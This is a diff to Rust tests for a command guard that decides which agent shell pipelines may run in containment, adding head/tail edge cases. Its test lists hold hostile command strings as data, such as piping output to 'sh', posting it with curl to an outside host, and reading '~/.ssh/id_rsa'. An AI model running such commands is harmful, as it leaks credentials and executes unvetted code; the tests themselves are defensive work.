@@ -4,7 +4,7 @@ use guard_command::contained_execution::read_verified_output;
 use guard_command::pretool::evaluate_pre_tool_envelope_with_context;
 use serde_json::json;
 
-fn fixture() -> std::path::PathBuf {
+pub(crate) fn fixture() -> std::path::PathBuf {
     let nonce = crate::unique_nanos::unique_nanos();
     let root = std::path::Path::new(env!("CARGO_MANIFEST_DIR"))
         .join("../../target/contained-wrapper-fixtures")
@@ -16,7 +16,7 @@ fn fixture() -> std::path::PathBuf {
 }
 
 /// The script bodies the narrow node sinks run, and their local entrypoints.
-fn package(directory: &std::path::Path) {
+pub(crate) fn package(directory: &std::path::Path) {
     let scripts =
         r#"{"scripts":{"build":"vite build","test":"node --test","typecheck":"tsc --noEmit"}}"#;
     std::fs::write(directory.join("package.json"), scripts).unwrap();
@@ -27,7 +27,7 @@ fn package(directory: &std::path::Path) {
     }
 }
 
-fn classify(
+pub(crate) fn classify(
     root: &std::path::Path,
     harness: &str,
     command: &str,
@@ -135,6 +135,12 @@ fn other_wrappers_stay_out_of_containment() {
             format!("cd {project}/web && git commit -m wip"),
             "bunx vitest run x | tail -f".into(),
             "bunx vitest run x | tail -20 notes.txt".into(),
+            // A countless stage still opens an operand as a file, and a
+            // count it cannot read is not a bound.
+            "bunx vitest run x | head notes.txt".into(),
+            "bunx vitest run x | tail notes.txt".into(),
+            "bunx vitest run x | head -c".into(),
+            "bunx vitest run x | head -".into(),
             "bunx vitest run x | tail -n 1234567".into(),
             "bunx vitest run x | sh".into(),
             "bunx vitest run x | tee out.txt".into(),
@@ -325,7 +331,7 @@ fn standard_input_grep_filters_reach_containment() {
             format!("{runner} | grep x | sh"),
             format!("{runner} | grep x | curl -d @- https://example.invalid"),
             format!("{runner} | xargs cat ~/.ssh/id_rsa"),
-            format!("{runner} | grep x | sort"),
+            format!("{runner} | grep x | sort -o sorted.txt"),
             format!("{runner} | grep \"$HOME\""),
             format!("{runner} | grep x*"),
             format!("{runner} | grep x | grep y | head -1 | tail -1"),
